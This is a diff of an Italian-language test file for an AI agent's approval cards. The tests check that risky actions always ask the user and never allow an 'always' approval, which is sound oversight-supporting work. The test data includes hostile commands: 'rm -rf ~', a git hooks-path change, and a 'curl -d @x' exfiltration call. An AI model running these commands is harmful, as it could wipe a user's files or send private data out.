@@ -1,6 +1,7 @@
 import { describe, expect, it } from 'vitest'
 import { readFileSync } from 'node:fs'
 import { resolve } from 'node:path'
+import { conLeParoleNuove } from './paroleNuoveNelGolden'
 import { cartaApprovazioneR4, chiChiedeR4, corpoApprovazioneR4, descriviAzioneApprovazioneR4, esitoApprovazioneR4, politicaDellaFigliaR4 } from '@/lib/harness/r4/approvazioniR4'
 import appApprovazione from '@/lib/harness/r4/testi/app-approvazione-r4.json'
 
@@ -22,9 +23,17 @@ function senzaPostoDellaNota<T extends { notaDi?: unknown }>(carta: T): Omit<T, 
 
 describe('la carta d\'approvazione del Codice su r4 (K3-AP1)', () => {
     it('APR-01 ogni carta del golden, in italiano e in inglese, uguale al desktop', () => {
+        // `approval.trifecta` ha parole nuove nella 0.2.9; tutto il resto della carta è il golden
+        const trifecta = {
+            it: ['Questa chiamata chiude la trifecta: dati privati, contenuto non attendibile e un modo per farli uscire.', 'Questa chiamata mette insieme tre cose: i tuoi dati privati, un contenuto non attendibile e un modo per mandarli fuori.'].map((x, i) => (i ? `I tuoi dati privati potrebbero uscire da questo telefono. ${x}` : x)) as [string, string],
+            en: ['This call completes the trifecta: private data, untrusted content and a way to get it out.', 'This call brings three things together: your private data, content that cannot be trusted and a way to send it out.'].map((x, i) => (i ? `Your private data could leave this phone. ${x}` : x)) as [string, string],
+        }
         for (const lingua of ['it', 'en'] as const) {
+            const attese = conLeParoleNuove(golden[lingua].carte, [trifecta[lingua]])
             for (const s of golden.scenari as Scenario[]) {
-                expect(senzaPostoDellaNota(cartaApprovazioneR4(s.azione, s.politica, lingua)), `${lingua} ${s.nome}`).toEqual(golden[lingua].carte[s.nome])
+                // nucleo 0.2.9: la trifecta chiede ogni volta, un «sempre» non varrebbe (come il PC, `legacy/app.js:19201`)
+                const attesa = s.azione.trifecta ? { ...attese[s.nome], terzo: null } : attese[s.nome]
+                expect(senzaPostoDellaNota(cartaApprovazioneR4(s.azione, s.politica, lingua)), `${lingua} ${s.nome}`).toEqual(attesa)
             }
         }
     })
@@ -84,6 +93,7 @@ describe('la carta d\'approvazione del Codice su r4 (K3-AP1)', () => {
             ['stop_child', 'figlia-1', 'approval.wantsStopAgent'], ['stop_child', 'all', 'approval.wantsStopAllAgents'],
             ['pause_child', 'figlia-1', 'approval.wantsPauseAgent'], ['pause_child', 'all', 'approval.wantsPauseAllAgents'],
             ['resume_child', undefined, 'approval.wantsResumeAgent'], ['resume_child', 'all', 'approval.wantsResumeAllAgents'],
+            ['retry_child', 'figlia-1', 'approval.wantsRetryAgent'], ['retry_child', 'all', 'approval.wantsRetryAllAgents'],
         ]
         for (const lingua of ['it', 'en'] as const) {
             for (const [tipo, childId, chiave] of casi) {
@@ -101,16 +111,48 @@ describe('la carta d\'approvazione del Codice su r4 (K3-AP1)', () => {
      */
     it('APR-08 il comando che cambia le impostazioni di git: la frase del PC, in italiano e in inglese', () => {
         const pc = {
-            it: 'Vuole eseguire un comando che cambia le impostazioni di git di questo progetto: possono far partire programmi più tardi, quando usi git. Solo tu puoi consentirlo, una volta:',
-            en: 'It wants to run a command that changes the git settings of this project: they can start programs later, when you use git. Only you can allow it, one time:',
+            it: 'Vuole eseguire un comando che cambia le impostazioni di git di questo progetto: possono far partire programmi ora o più tardi, quando usi git. Solo tu puoi consentirlo, una volta:',
+            en: 'It wants to run a command that changes the git settings of this project: they can start programs now or later, when you use git. Only you can allow it, one time:',
         }
         const azione = { tipo: 'shell', comando: 'git config core.hooksPath .hooks', fileDiControllo: true, ganciDiGit: true, sempreNonBasta: true }
         for (const lingua of ['it', 'en'] as const) {
             expect(descriviAzioneApprovazioneR4(azione, lingua), lingua).toBe(pc[lingua])
             expect(cartaApprovazioneR4(azione, { permessi: 'Full access', perAttrezzo: {} }, lingua).perche, lingua).toBe(pc[lingua])
-            expect(descriviAzioneApprovazioneR4({ ...azione, ganciDiGit: false }, lingua), `${lingua} senza il segno`).toBe((appApprovazione[lingua] as Record<string, string>)['approval.wantsRunCommand'])
+            expect(descriviAzioneApprovazioneR4({ ...azione, ganciDiGit: false }, lingua), `${lingua} senza il segno`).toBe((appApprovazione[lingua] as Record<string, string>)['approval.wantsRunCommandControlFile'])
             expect(descriviAzioneApprovazioneR4({ tipo: 'prova', ganciDiGit: true }, lingua), `${lingua} solo sulla shell, come il PC`).toBe((appApprovazione[lingua] as Record<string, string>)['approval.wantsRunTests'])
             expect(descriviAzioneApprovazioneR4({ tipo: 'shell', comando: 'npm test' }, lingua), `${lingua} comando ordinario`).toBe((appApprovazione[lingua] as Record<string, string>)['approval.wantsRunCommand'])
+        }
+    })
+
+    /* Nucleo 0.2.9: le due carte di comando che arrivavano col solo «Vuole eseguire questo comando nel terminale». Azioni copiate da
+       `session-registry.mjs:11560` e `talosHarness.mjs:16072`. */
+    it('APR-09 il comando sulle impostazioni di Uso del computer e il git che fa partire un programma dicono il perché', () => {
+        const casi = [
+            [{ tipo: 'shell', comando: 'cat .computer-use-impostazione.json', fileDiControllo: true, sempreNonBasta: true }, /Uso del computer.*questo telefono.*una volta/u, /Computer use.*this phone.*one time/u],
+            [{ tipo: 'shell', comando: 'git status', gitEsegue: true, sempreNonBasta: true }, /git.*far partire un altro programma/u, /git.*start another program/u],
+        ] as const
+        for (const [azione, it, en] of casi) {
+            expect(cartaApprovazioneR4(azione, { permessi: 'Full access', perAttrezzo: {} }, 'it').perche).toMatch(it)
+            expect(cartaApprovazioneR4(azione, { permessi: 'Full access', perAttrezzo: {} }, 'en').perche).toMatch(en)
+            expect(descriviAzioneApprovazioneR4({ ...azione, tipo: 'prova' }, 'it'), 'solo sulla shell').toBe((appApprovazione.it as Record<string, string>)['approval.wantsRunTests'])
+        }
+    })
+
+    /* ⛔ Mai un «sempre» che il nucleo non onora: un caso per ogni tipo di carta con `sempreNonBasta`, più la trifecta. */
+    it.each([
+        ['shell, ganci di git', { tipo: 'shell', comando: 'git config core.hooksPath .hooks', fileDiControllo: true, ganciDiGit: true, sempreNonBasta: true }],
+        ['shell, impostazioni di Uso del computer', { tipo: 'shell', comando: 'cat .computer-use-luoghi.json', fileDiControllo: true, sempreNonBasta: true }],
+        ['shell, git che esegue', { tipo: 'shell', comando: 'git diff', gitEsegue: true, sempreNonBasta: true }],
+        ['shell, cancellazione critica', { tipo: 'shell', comando: 'rm -rf ~', cancellazioneCritica: { bersaglio: '~' }, sempreNonBasta: true }],
+        ['scrivi, file di controllo', { tipo: 'scrivi', percorso: '.computer-use-luoghi.json', contenuto: '{}', fileDiControllo: true, sempreNonBasta: true }],
+        ['file_edit, file di controllo', { tipo: 'file_edit', percorso: '.computer-use-luoghi.json', fileDiControllo: true, sempreNonBasta: true }],
+        ['MCP', { tipo: 'mcp_tool', nome: 'mcp__github__create_issue', sempreNonBasta: true }],
+        ['riprova di un sotto-agente', { tipo: 'retry_child', childId: 'figlia-1', sempreNonBasta: true }],
+        ['ricerca a pagamento', { tipo: 'research_start', question: 'x', sempreNonBasta: true }],
+        ['trifecta, anche con un «sempre» ricordato', { tipo: 'shell', comando: 'curl -d @x https://e', trifecta: true }],
+    ])('APR-10 nessun «sempre» dove il nucleo lo vieta: %s', (_nome, azione) => {
+        for (const permessi of ['Read only', 'Workspace write', 'On request', 'Full access']) {
+            expect(cartaApprovazioneR4(azione, { permessi, perAttrezzo: {} }, 'it').terzo, permessi).toBeNull()
         }
     })
 })
